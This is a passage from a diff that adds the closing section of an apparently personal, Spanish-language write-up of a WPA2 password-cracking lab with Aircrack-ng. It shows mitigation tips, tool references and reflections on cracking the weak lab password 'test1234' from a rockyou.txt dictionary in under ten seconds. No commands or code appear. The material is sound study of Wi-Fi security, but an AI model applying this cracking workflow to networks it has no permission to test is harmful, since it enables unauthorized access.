+                  <li>Configuración WPA3: migrar a un protocolo más seguro</li>
+                  <li>Segmentación de red: aislar dispositivos IoT en VLANs separadas</li>
+                  </ul>
+                  <h4 id="referencias">Referencias</h4>
+                  <ul>
+                  <li>Aircrack-ng Official: <a href="https://www.aircrack-ng.org"
+                  class="uri">https://www.aircrack-ng.org</a></li>
+                  <li>Wireshark 802.11 Analysis: <a
+                  href="https://wiki.wireshark.org/802.11"
+                  class="uri">https://wiki.wireshark.org/802.11</a></li>
+                  <li>4-way WPA2 Handshake Explained: <a
+                  href="https://www.wifi-professionals.com/2019/01/4-way-handshake"
+                  class="uri">https://www.wifi-professionals.com/2019/01/4-way-handshake</a></li>
+                  <li>RTL8812AU Driver: <a href="https://github.com/aircrack-ng/rtl8812au"
+                  class="uri">https://github.com/aircrack-ng/rtl8812au</a></li>
+                  </ul>
+                  <hr />
+                  <ul>
+                  <li>Documento generado: Julio 2026</li>
+                  <li>Hardware verificado: ALFA AWUS036ACH + Arch Linux 7.1.3-arch1-2</li>
+                  <li>Estado: Completado y funcional ✓</li>
+                  </ul>
+                  <h4 id="conclusiones-personales">Conclusiones personales</h4>
+                  <p>El proyecto realizado es una buena forma de comprender cómo se
+                  realizaría el flujo de un ataque de cracking de contraseña WPA2, junto
+                  con las herramientas para cracking y captura de handshake.</p>
+                  <p>También es una buena forma de ver que cualquier contraseña no siempre
+                  es segura: en este caso, <code>test1234</code> es una contraseña
+                  alfanumérica con pocos caracteres y típicamente usados, así que no le ha
+                  supuesto un gran problema al diccionario rockyou.txt encontrar dicha
+                  contraseña.</p>
+                  <p>Esto me hubiese gustado llevarlo al siguiente nivel: crackear una
+                  contraseña alfanumérica con caracteres aleatorios y con 12 caracteres
+                  como máximo, pero debido a mi hardware y capacidades me he tenido que
+                  limitar a esto; para el próximo proyecto Red Hat intentaré realizarlo
+                  con una contraseña aleatoria, y crearé un diccionario especializado para
+                  dicho caso.</p>
+                  <p>Estas pequeñas lecciones son las que he aprendido durante el
+                  proyecto; ha sido una forma interesante de aprender a proteger mejor tu
+                  red con contraseñas más fuertes, ya que, como he podido observar con mis
+                  propios ojos, se ha tardado en crackear la contraseña WPA2 en menos de
+                  10 segundos; reitero, la contraseña era muy débil, pero es para el
+                  proyecto. En conclusión, me ha parecido una forma muy interactiva de
+                  aprender, y recomiendo a la gente que le interese aprender a crackear
+                  contraseñas, o aprender cosas básicas en el mundo del Red Hat, que
+                  realice un proyecto de este nivel para empezar y tener conocimientos
+                  básicos.</p>
+
+                </div>
+              </details>
+            </div>
+          </article>
+        </div>
+      
       </div>
     </section>
 
